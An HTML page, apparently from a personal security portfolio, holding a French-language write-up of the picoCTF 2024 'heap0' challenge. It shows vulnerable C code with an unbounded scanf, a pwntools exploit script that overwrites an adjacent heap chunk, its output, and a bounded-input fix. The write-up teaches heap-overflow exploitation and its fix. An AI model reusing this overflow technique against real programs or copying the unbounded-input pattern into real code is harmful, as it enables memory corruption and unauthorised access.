@@ -1,0 +1,165 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>heap0 (picoCTF) — 0dyss3y</title>
+<meta name="description" content="Writeup CTF Pwn : débordement de tampon sur le tas (heap overflow) pour écraser une variable de contrôle adjacente — picoCTF 2024, par 0dyss3y (Shadowalker).">
+<link rel="canonical" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/picoctf-heap0.html">
+<link rel="alternate" hreflang="fr" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/picoctf-heap0.html">
+<link rel="alternate" hreflang="en" href="https://einstein306.github.io/0dyss3y-site/en/writeups/ctf/picoctf-heap0.html">
+<link rel="alternate" hreflang="x-default" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/picoctf-heap0.html">
+<meta property="og:type" content="article">
+<meta property="og:title" content="heap0 (picoCTF) — 0dyss3y">
+<meta property="og:description" content="Pwn : débordement de tampon sur le tas (heap overflow), picoCTF 2024.">
+<meta property="og:url" content="https://einstein306.github.io/0dyss3y-site/writeups/ctf/picoctf-heap0.html">
+<meta property="og:image" content="../../assets/img/og-image.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" type="image/svg+xml" href="../../assets/img/favicon.svg">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../../assets/css/tokens.css">
+<link rel="stylesheet" href="../../assets/css/base.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+</head>
+<body>
+<a class="skip-link" href="#contenu">Aller au contenu</a>
+<div class="reading-progress" aria-hidden="true"></div>
+<div class="mobile-header">
+  <a href="../../index.html" class="identity-handle mono">0dyss3y</a>
+  <div style="display:flex; gap:.5rem;">
+    <button class="icon-btn" type="button" data-theme-toggle aria-pressed="false" aria-label="Changer de thème">◐</button>
+    <button class="hamburger" type="button" data-menu-toggle aria-expanded="false" aria-controls="sidebar" aria-label="Ouvrir le menu"><span></span><span></span><span></span></button>
+  </div>
+</div>
+<div class="layout">
+  <aside class="sidebar" id="sidebar">
+    <div class="identity">
+      <div class="identity-initials" aria-hidden="true">JK</div>
+      <div class="identity-handle mono">0dyss3y</div>
+      <div class="identity-name">Joël Ekoué Kouvahe</div>
+      <div class="identity-title">Pentester AD &amp; réseau · Analyste SOC · Formateur en cybersécurité</div>
+    </div>
+    <div class="identity-links">
+      <a href="https://github.com/Einstein306" target="_blank" rel="noopener">↗ GitHub</a>
+      <a href="https://www.linkedin.com/in/joël-ekoue-kouvahe-562a71261" target="_blank" rel="noopener">↗ LinkedIn</a>
+      <a href="mailto:kouvahejoel4@gmail.com">✉ kouvahejoel4@gmail.com</a>
+    </div>
+    <div class="tag-row" aria-label="Domaines couverts">
+      <span class="tag" data-type="infra">AD</span><span class="tag" data-type="offensif">PENTEST</span>
+      <span class="tag" data-type="defensif">SIEM</span><span class="tag" data-type="infra">NETWORK</span>
+      <span class="tag" data-type="offensif">WEB</span><span class="tag" data-type="infra">CTF</span>
+    </div>
+    <nav class="main-nav" aria-label="Navigation principale">
+      <a href="../../index.html">Accueil</a>
+      <a href="../../projets.html">Projets</a>
+      <a href="../../writeups.html" aria-current="page">Writeups</a>
+      <a href="../../parcours.html">Parcours</a>
+      <a href="../../certifications.html">Certifications</a>
+      <a href="../../a-propos.html">À propos</a>
+    </nav>
+    <a class="btn btn-block" href="#" aria-disabled="true" title="CV bientôt disponible">↓ Télécharger mon CV</a>
+    <div class="sidebar-foot">
+      <div class="lang-switch" role="group" aria-label="Langue">
+        <a class="icon-btn is-active" href="picoctf-heap0.html" data-lang-link="fr" aria-current="true">FR</a>
+        <a class="icon-btn" href="../../en/writeups/ctf/picoctf-heap0.html" data-lang-link="en">EN</a>
+      </div>
+    </div>
+  </aside>
+
+  <main class="content" id="contenu">
+    <div class="container">
+      <nav class="breadcrumb" aria-label="Fil d'Ariane"><a href="../../writeups.html#ctf">Writeups</a> / CTF / heap0</nav>
+      <header>
+        <div class="card-meta">
+          <span class="tag" data-type="offensif">PWN</span>
+          <span>picoCTF 2024</span><span>·</span><span>Easy</span><span>·</span><span>Auteur : Shadowalker</span>
+        </div>
+        <h1>heap0</h1>
+        <p class="lede">Deux petites allocations <code>malloc()</code> consécutives, une écriture non bornée avec <code>scanf("%s", ...)</code> : le débordement ne touche pas la pile mais déborde directement dans le chunk heap voisin — et le programme affiche lui-même les adresses nécessaires pour viser juste.</p>
+      </header>
+
+      <h2>Contexte &amp; énoncé</h2>
+      <p><em>« Are overflows just a stack concern? »</em> — connexion via <code>nc tethys.picoctf.net &lt;port&gt;</code>. Fichiers fournis : le binaire <code>chall</code> et son source <code>chall.c</code>.</p>
+
+      <h2>Reconnaissance</h2>
+      <p>Le programme alloue deux variables globales sur le tas via <code>malloc()</code>, l'une après l'autre :</p>
+      <pre><code>#define INPUT_DATA_SIZE 5
+#define SAFE_VAR_SIZE 5
+
+char *safe_var;
+char *input_data;
+
+void init() {
+    input_data = malloc(INPUT_DATA_SIZE);
+    strncpy(input_data, "pico", INPUT_DATA_SIZE);
+    safe_var = malloc(SAFE_VAR_SIZE);
+    strncpy(safe_var, "bico", SAFE_VAR_SIZE);
+}</code></pre>
+      <p>La condition de victoire se trouve dans <code>check_win()</code> :</p>
+      <pre><code>void check_win() {
+    if (strcmp(safe_var, "bico") != 0) {
+        // affiche flag.txt
+    } else {
+        printf("Looks like everything is still secure!\n");
+    }
+}</code></pre>
+      <p>Il faut donc que <code>safe_var</code> ne contienne plus exactement <code>"bico"</code> au moment de l'appel. Le menu propose une option d'écriture :</p>
+      <pre><code>void write_buffer() {
+    printf("Data for buffer: ");
+    scanf("%s", input_data);
+}</code></pre>
+      <p><code>scanf("%s", ...)</code> ne borne la lecture à aucune taille : c'est une écriture hors-limites sur le <strong>tas</strong>, pas sur la pile — d'où le titre du challenge.</p>
+
+      <h2>Démarche</h2>
+      <p><code>input_data</code> et <code>safe_var</code> sont alloués coup sur coup. Sur glibc, deux petites allocations consécutives de ce type atterrissent généralement dans des chunks heap adjacents. En écrivant plus de 5 octets dans <code>input_data</code>, le débordement se poursuit directement dans le chunk suivant et écrase le contenu de <code>safe_var</code>.</p>
+      <p>Le programme facilite l'exploitation en exposant lui-même les adresses réelles des deux buffers via l'option « 1. Print Heap », affichée automatiquement au démarrage :</p>
+      <pre><code>[*]   0x...2b0  ->   pico
+[*]   0x...2d0  ->   bico</code></pre>
+      <p>Il suffit de calculer la différence entre les deux adresses pour connaître l'offset exact de padding à envoyer avant d'atteindre <code>safe_var</code>, sans avoir à le deviner ni à faire du bruteforce.</p>
+      <p>Étapes : se connecter et lire les adresses de <code>input_data</code>/<code>safe_var</code> affichées au démarrage, calculer <code>offset = safe_var - input_data</code>, choisir l'option 2 (Write to buffer) et envoyer <code>offset</code> octets de bourrage suivis de n'importe quelle valeur pour écraser <code>safe_var</code>, puis choisir l'option 4 (Print Flag).</p>
+      <pre><code>from pwn import *
+import re
+
+io = remote("tethys.picoctf.net", &lt;PORT&gt;)
+
+banner = io.recvuntil(b"Enter your choice: ")
+addrs = [int(x, 16) for x in re.findall(r'0x[0-9a-fA-F]+', banner.decode(errors="ignore"))]
+input_addr, safe_addr = addrs[0], addrs[1]
+offset = safe_addr - input_addr
+log.info(f"input_data = {hex(input_addr)}")
+log.info(f"safe_var   = {hex(safe_addr)}")
+log.info(f"offset     = {offset}")
+
+io.sendline(b"2")
+io.recvuntil(b"Data for buffer: ")
+io.sendline(b"A" * offset + b"PWNED")
+
+io.sendlineafter(b"Enter your choice: ", b"4")
+io.interactive()</code></pre>
+
+      <h2>Solution</h2>
+      <pre><code>[*] input_data = 0x6281ee76c2b0
+[*] safe_var   = 0x6281ee76c2d0
+[*] offset     = 32
+
+YOU WIN</code></pre>
+      <p>L'offset observé est de 32 octets alors que chaque buffer ne fait que 5 octets demandés : l'allocateur glibc arrondit chaque petit chunk à une taille minimale alignée (16 octets de données utiles + 16 octets de métadonnées/alignement sur une architecture 64 bits), d'où l'écart réel entre les deux adresses. <code>strcmp(safe_var, "bico")</code> échoue désormais, <code>check_win()</code> affiche le flag.</p>
+      <p class="flag-masked">Flag : picoCTF{••••••••••••••••••••••••}</p>
+
+      <h2>Ce que j'en retiens</h2>
+      <p>Un débordement de tampon n'est pas un problème réservé à la pile (canari, adresse de retour) : le tas est tout aussi vulnérable dès qu'une écriture n'est pas bornée (<code>scanf("%s", ...)</code> sans limite de taille), et peut permettre d'écraser des données de contrôle adjacentes sans jamais toucher au flux d'exécution directement. Correctif possible : <code>scanf("%4s", input_data)</code> ou <code>fgets</code> avec une taille bornée.</p>
+
+      <h2>Outils utilisés</h2>
+      <p>Lecture de code source, Python/<code>pwntools</code> (<code>remote</code>, parsing par expression régulière des adresses affichées par le binaire).</p>
+
+      <p class="signoff">C'était Shadowalker…</p>
+    </div>
+    <footer class="site-footer"><div class="container"><nav class="footer-nav" aria-label="Navigation secondaire"><a href="../../articles.html">Articles</a></nav>
+      <p>© 2026 Joël Ekoué Kouvahe (0dyss3y).</p></div></footer>
+  </main>
+</div>
+<script src="../../assets/js/main.js"></script>
+</body>
+</html>
